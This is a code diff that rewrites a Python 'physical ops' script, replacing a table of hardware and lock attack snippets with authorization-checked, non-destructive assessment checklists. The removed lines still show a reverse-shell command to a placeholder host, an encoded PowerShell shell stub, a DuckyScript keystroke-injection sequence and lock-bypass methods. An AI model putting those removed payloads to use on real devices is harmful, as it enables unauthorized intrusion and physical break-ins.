@@ -1,49 +1,67 @@
 #!/usr/bin/env python3
-"""
-PHYSICAL-OPS — Physical Security & Hardware Attacks
-Run: python3 Skills/physical-ops/scripts/physical_ops.py <action>
-Actions: uart, jtag, badusb, lock
+"""Authorized physical-security assessment checklist generator.
+
+This module does not emit HID payloads, shell commands, lock-bypass methods or
+instructions for covert entry. It provides non-destructive assessment checks.
 """
 import sys
+from pathlib import Path
 
-PAYLOADS = {
-    'uart': [
-        "Connect: GND->GND, RX->TX, TX->RX at 115200 8N1",
-        "screen /dev/ttyUSB0 115200",
-        "stty -F /dev/ttyUSB0 115200 raw",
-        "echo 'AT' > /dev/ttyUSB0"
+REPO_ROOT = Path(__file__).resolve().parents[3]
+sys.path.insert(0, str(REPO_ROOT))
+from scope_guard import require_physical_tests
+
+CHECKLISTS = {
+    "uart": [
+        "Confirm written authorization and device ownership.",
+        "Identify candidate test pads using the vendor service documentation.",
+        "Measure reference voltage before attaching any interface.",
+        "Use an isolated, current-limited adapter and a read-only console workflow.",
+        "Do not send commands or alter boot configuration without a separately approved test plan.",
+        "Record device identifiers, observations and evidence timestamps."
     ],
-    'jtag': [
-        "JTAG Pinout: TCK, TMS, TDI, TDO, GND, Vref",
-        "OpenOCD: openocd -f interface/jlink.cfg -f target/stm32.cfg",
-        "urjtag: jtagpaul++",
-        "JTAGenum: arduino jtagenum.ino"
+    "jtag": [
+        "Confirm the target is an approved lab device and record its serial number.",
+        "Use vendor documentation to identify debug interfaces.",
+        "Check whether debug access is disabled or protected by the intended lifecycle policy.",
+        "Use a vendor-approved debugger in read-only mode.",
+        "Do not dump production secrets, alter fuses or write firmware during this checklist."
     ],
-    'badusb': [
-        "DuckyScript: DELAY 1000 | GUI r | STRING cmd",
-        "bash -i > /dev/tcp/attacker/4444 0>&1",
-        "powershell -enc base64_shell",
-        "HID aliases via Teensy"
+    "badusb": [
+        "Confirm the endpoint and USB-control policy are in scope.",
+        "Use a benign HID test fixture that performs no shell execution or data collection.",
+        "Verify device-control alerts, endpoint policy and user-visible prompts.",
+        "Capture policy decisions and detection telemetry.",
+        "Remove the test device and verify endpoint recovery."
     ],
-    'lock': [
-        "Shim method: 3D printed wafer key shim",
-        "Bump keys: apply torsion + impact",
-        "Decoder scope: view pin depths",
-        "Lishi picks: profile matching"
+    "lock": [
+        "Confirm written authorization from the physical asset owner.",
+        "Review access-control design, key custody and maintenance records.",
+        "Use manufacturer-approved inspection fixtures and non-destructive methods.",
+        "Record control gaps without attempting covert entry or bypass.",
+        "Escalate any safety-critical defect to the facility owner."
     ]
 }
 
-def main():
-    action = sys.argv[1] if len(sys.argv) > 1 else 'help'
-    
-    if action in PAYLOADS:
-        print(f"=== {action.upper()} ===")
-        for p in PAYLOADS[action]:
-            print(p)
-    else:
-        print("Usage: physical_ops.py <action>")
-        print("Actions:", list(PAYLOADS.keys()))
-        sys.exit(1)
 
-if __name__ == '__main__':
-    main()
+def main():
+    action = sys.argv[1] if len(sys.argv) > 1 else "help"
+    if action not in CHECKLISTS:
+        print("Usage: physical_ops.py <uart|jtag|badusb|lock>")
+        return 1
+
+    try:
+        require_physical_tests()
+    except PermissionError as exc:
+        print("[BLOCKED]", exc)
+        return 2
+
+    print(f"=== AUTHORIZED {action.upper()} ASSESSMENT CHECKLIST ===")
+    for index, item in enumerate(CHECKLISTS[action], 1):
+        print(f"{index}. {item}")
+    print("\nChecklist only: no device commands or physical actions were executed.")
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
